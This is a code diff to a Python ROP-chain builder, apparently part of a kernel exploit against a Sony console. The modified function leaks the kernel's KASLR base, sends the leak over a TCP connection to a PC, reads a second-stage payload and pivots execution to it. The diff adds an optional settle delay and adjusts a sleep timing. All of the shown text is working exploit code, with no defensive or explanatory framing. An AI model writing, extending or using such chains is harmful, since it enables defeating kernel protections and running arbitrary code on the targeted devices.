@@ -3,7 +3,7 @@ import struct
 from rop import *
 
 
-def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
+def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest, settle_us=0):
     """KASLR leak → send leak to PC → read payload → pivot to it.
 
     conn_fd_addr: where the exploit stored the TCP conn_fd.
@@ -13,6 +13,10 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     Must fit in 1280 bytes.
     """
     r = Rop(N, LC, LK_base, base)
+
+    # Optional settle window before opening the route socket (off by default)
+    if settle_us:
+        r.sleep(settle_us)
 
     # ── Route socket via raw LK_SOCKET syscall ──
     # LK_SOCKET(domain, type, proto) — 3 args only, no Sony wrapper
@@ -30,8 +34,8 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.pop_rsi(0)
     r.call_lk('write')
 
-    # usleep(100ms) — let kernel process the route lookup
-    r.sleep(100000)
+    # usleep(200ms with settle, 100ms default) — let kernel process the lookup
+    r.sleep(200000 if settle_us else 100000)
 
     # read(route_fd, rtm_buf, 0x1EF) — same buffer
     t_r = r.target()
